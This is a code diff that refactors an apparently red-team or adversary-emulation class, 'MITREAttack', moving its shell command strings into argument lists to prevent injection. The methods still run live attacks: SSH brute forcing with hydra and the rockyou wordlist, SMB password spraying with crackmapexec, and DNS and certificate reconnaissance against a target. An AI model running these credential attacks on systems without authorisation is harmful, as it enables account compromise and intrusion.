@@ -126,13 +126,13 @@ class MITREAttack:
 
     def T1583_001_acquire_infrastructure_domains(self, target):
         self.log(f"[*] T1583.001: Domain reconnaissance for {target}")
-        output = self.run_command(f"dig {target} ANY +noall +answer; nslookup {target}")
+        output = safe_exec.run_seq([["dig", f"{target}", "ANY", "+noall", "+answer"], ["nslookup", f"{target}"]])
         self.results['T1583_001'] = output
         return output
 
     def T1583_002_acquire_infrastructure_dns(self, target):
         self.log(f"[*] T1583.002: DNS enumeration for {target}")
-        output = self.run_command(f"host -t NS {target}; host -t MX {target}; host -t SOA {target}")
+        output = safe_exec.run_seq([["host", "-t", "NS", f"{target}"], ["host", "-t", "MX", f"{target}"], ["host", "-t", "SOA", f"{target}"]])
         self.results['T1583_002'] = output
         return output
 
@@ -189,10 +189,10 @@ class MITREAttack:
 
     def T1588_003_obtain_signed_binary(self, target):
         self.log(f"[*] T1588.003: Checking signing certificates for {target}")
-        output = self.run_command(
-            f"openssl s_client -connect {target}:443 -showcerts </dev/null 2>/dev/null | "
-            f"openssl x509 -noout -text 2>/dev/null | grep -E 'Issuer|Subject|Not Before|Not After'"
-        )
+        output = safe_exec.run_capture([
+            ["openssl", "s_client", "-connect", f"{target}:443", "-showcerts"],
+            ["openssl", "x509", "-noout", "-text"],
+            ["grep", "-E", "Issuer|Subject|Not Before|Not After"]])[0]
         self.results['T1588_003'] = output
         return output
 
@@ -233,10 +233,10 @@ class MITREAttack:
 
     def T1133_external_remote_services(self, target):
         self.log(f"[*] T1133: Brute forcing remote services on {target}")
-        output = self.run_command(
-            f"hydra -L /usr/share/wordlists/metasploit/unix_users.txt "
-            f"-P /usr/share/wordlists/rockyou.txt {target} ssh -t 4 -f 2>/dev/null | tail -20",
-            timeout=120
+        output = safe_exec.run_lines(
+            ["hydra", "-L", "/usr/share/wordlists/metasploit/unix_users.txt",
+             "-P", "/usr/share/wordlists/rockyou.txt", f"{target}", "ssh", "-t", "4", "-f"],
+            tail=20, timeout=120
         )
         self.results['T1133'] = output
         return output
@@ -269,10 +269,11 @@ class MITREAttack:
 
     def T1078_valid_accounts(self, target):
         self.log(f"[*] T1078: Password spraying on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -u /usr/share/seclists/Usernames/top-usernames-shortlist.txt "
-            f"-p 'Password123!' --continue-on-success 2>/dev/null | grep '+' | head -20",
-            timeout=60
+        output = safe_exec.run_lines(
+            ["crackmapexec", "smb", f"{target}", "-u",
+             "/usr/share/seclists/Usernames/top-usernames-shortlist.txt",
+             "-p", "Password123!", "--continue-on-success"],
+            contains="+", head=20, timeout=60
         )
         self.results['T1078'] = output
         return output
@@ -583,9 +584,10 @@ class MITREAttack:
 
     def T1110_brute_force(self, target):
         self.log(f"[*] T1110: Brute force attack on {target}")
-        output = self.run_command(
-            f"hydra -L /usr/share/wordlists/metasploit/unix_users.txt -P /usr/share/wordlists/rockyou.txt {target} ssh -t 4 -f 2>/dev/null | tail -10",
-            timeout=120)
+        output = safe_exec.run_lines(
+            ["hydra", "-L", "/usr/share/wordlists/metasploit/unix_users.txt",
+             "-P", "/usr/share/wordlists/rockyou.txt", f"{target}", "ssh", "-t", "4", "-f"],
+            tail=10, timeout=120)
         self.results['T1110'] = output
         return output
 
@@ -988,9 +990,10 @@ class MITREAttack:
 
     def T1568_dynamic_resolution(self, target):
         self.log(f"[*] T1568: Dynamic DNS resolution C2 on {target}")
-        output = self.run_command(
-            f"dig {target} A +short; dig {target} AAAA +short; dig {target} CNAME +short", timeout=15
-        )
+        output = safe_exec.run_seq([
+            ["dig", f"{target}", "A", "+short"],
+            ["dig", f"{target}", "AAAA", "+short"],
+            ["dig", f"{target}", "CNAME", "+short"]], timeout=15)
         self.results['T1568'] = output
         return output
 
